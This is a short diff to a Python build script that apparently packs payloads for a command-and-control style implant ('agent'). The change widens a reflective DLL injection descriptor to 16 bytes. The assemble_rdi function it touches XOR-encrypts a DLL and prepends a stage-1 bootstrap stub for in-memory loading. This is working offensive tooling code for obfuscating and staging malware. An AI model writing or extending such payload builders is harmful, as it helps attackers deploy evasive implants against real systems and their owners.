@@ -36,7 +36,10 @@ INCLUDE_CONFIG_H = _AGENT_CODE_DIR / "include" / "config.h"
 RDI_MAGIC = 0x53524449          # "IDRS"
 RDI_VERSION = 1
 RDI_FLAGS = 0
-RDI_DESCRIPTOR_SIZE = 12
+# Frozen contract (docs/specs/rdi-bootstrap.md): 16-byte descriptor, DLL
+# bytes start at descriptor+16. Fields are 12 bytes; the last 4 are
+# reserved zero padding so the stage-1 offset stays a clean 16.
+RDI_DESCRIPTOR_SIZE = 16
 
 TRANSPORT_DEFINES = {
     "http": "#define HTTP_TRANSPORT",
@@ -364,6 +367,7 @@ def assemble_rdi(bootstrap: bytes, dll: bytes) -> bytes:
     descriptor = struct.pack("<II", RDI_MAGIC, len(dll))
     descriptor += bytes([xor_key, RDI_VERSION])
     descriptor += struct.pack("<H", RDI_FLAGS)
+    descriptor += b"\x00\x00\x00\x00"    # reserved: DLL starts at +16 (frozen)
     assert len(descriptor) == RDI_DESCRIPTOR_SIZE
     encrypted = bytes(b ^ xor_key for b in dll)
     return bootstrap + descriptor + encrypted
